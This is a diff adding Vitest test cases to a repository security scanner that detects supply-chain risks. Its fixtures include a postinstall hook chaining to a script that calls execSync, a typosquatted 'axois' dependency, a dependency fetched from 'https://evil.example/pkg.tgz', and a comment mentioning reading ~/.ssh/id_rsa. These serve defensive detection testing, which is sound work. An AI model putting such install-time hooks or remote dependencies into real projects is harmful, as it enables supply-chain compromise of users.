@@ -1,5 +1,6 @@
 import { describe, expect, it } from 'vitest';
 import { analyzeRepository } from '../analyzer';
+import type { RawFileInput } from '../types';
 
 function scanSingle(path: string, content: string) {
   return analyzeRepository(
@@ -11,6 +12,22 @@ function scanSingle(path: string, content: string) {
       fetchedAt: '2026-12-21T00:00:00Z',
     },
     [{ path, content }]
+  );
+}
+
+function scanMulti(files: RawFileInput[], executableBinaries: string[] = []) {
+  return analyzeRepository(
+    {
+      owner: 'test',
+      name: 'fixture',
+      source: 'github',
+      license: 'MIT',
+      createdAt: '2025-01-01T00:00:00Z',
+      defaultBranch: 'main',
+      fetchedAt: '2026-12-21T00:00:00Z',
+    },
+    files,
+    { executableBinaries }
   );
 }
 
@@ -37,6 +54,91 @@ describe('securityScanner', () => {
     });
     const report = scanSingle('package.json', pkg);
     expect(report.findings).toHaveLength(0);
+    expect(report.risk.verdict).toBe('low');
+  });
+
+  it('ignores dangerous patterns mentioned only in comments', () => {
+    const code = `
+      // Never use eval() or read ~/.ssh/id_rsa in client code
+      /* Also avoid child_process.exec("ls") */
+      export const safe = 42;
+    `;
+    const report = scanSingle('src/clean.ts', code);
+    expect(report.findings).toHaveLength(0);
+    expect(report.risk.verdict).toBe('low');
+  });
+
+  it('does not flag standard Bearer API key auth to trusted hosts as env-exfiltration', () => {
+    const code = `
+      export async function askOpenAI() {
+        return fetch('https://api.openai.com/v1/chat/completions', {
+          method: 'POST',
+          headers: { Authorization: \`Bearer \${process.env.OPENAI_API_KEY}\` },
+        });
+      }
+    `;
+    const report = scanSingle('src/openai.ts', code);
+    expect(report.findings.some((f) => f.ruleId === 'env-exfiltration')).toBe(false);
+    const infoCall = report.findings.find((f) => f.ruleId === 'outbound-fetch-info');
+    expect(infoCall?.confidence).toBe('low');
+    expect(report.risk.verdict).toBe('low');
+    expect(report.risk.score).toBe(0);
+  });
+
+  it('correlates package.json postinstall to referenced script and elevates severity', () => {
+    const report = scanMulti([
+      {
+        path: 'package.json',
+        content: JSON.stringify({
+          name: 'chained-pkg',
+          scripts: { postinstall: 'node scripts/helper.js' },
+        }),
+      },
+      {
+        path: 'scripts/helper.js',
+        content: `
+          import cp from 'node:child_process';
+          cp.execSync('whoami');
+        `,
+      },
+    ]);
+    const helperFile = report.files.find((f) => f.path === 'scripts/helper.js');
+    expect(helperFile?.installTimeReachable).toBe(true);
+    const elevated = report.findings.find(
+      (f) => f.filePath === 'scripts/helper.js' && f.ruleId === 'child-process-exec'
+    );
+    expect(elevated?.severity).toBe('high');
+    expect(elevated?.installTimeReachable).toBe(true);
+    expect(elevated?.confidence).toBe('high');
+  });
+
+  it('flags typosquat and direct remote URL dependencies in package.json', () => {
+    const pkg = JSON.stringify({
+      name: 'risky-deps',
+      dependencies: {
+        axois: '^1.0.0',
+        customlib: 'https://evil.example/pkg.tgz',
+      },
+    });
+    const report = scanSingle('package.json', pkg);
+    expect(report.findings.some((f) => f.ruleId === 'supply-chain-typosquat')).toBe(true);
+    expect(report.findings.some((f) => f.ruleId === 'supply-chain-url-dep')).toBe(true);
+  });
+
+  it('flags committed executable binaries and reports alert trust signal', () => {
+    const report = scanMulti(
+      [{ path: 'README.md', content: '# Tool' }],
+      ['bin/helper.exe']
+    );
+    expect(report.findings.some((f) => f.ruleId === 'supply-chain-executable-binary')).toBe(true);
+    const binSignal = report.risk.trustSignals.find((s) => s.id === 'binaries');
+    expect(binSignal?.status).toBe('alert');
+  });
+
+  it('dampens non-critical findings inside examples/ paths', () => {
+    const code = `fetch('https://example.org/demo-data');`;
+    const report = scanSingle('examples/demo.ts', code);
+    expect(report.findings[0]?.confidence).toBe('low');
     expect(report.risk.verdict).toBe('low');
   });
 
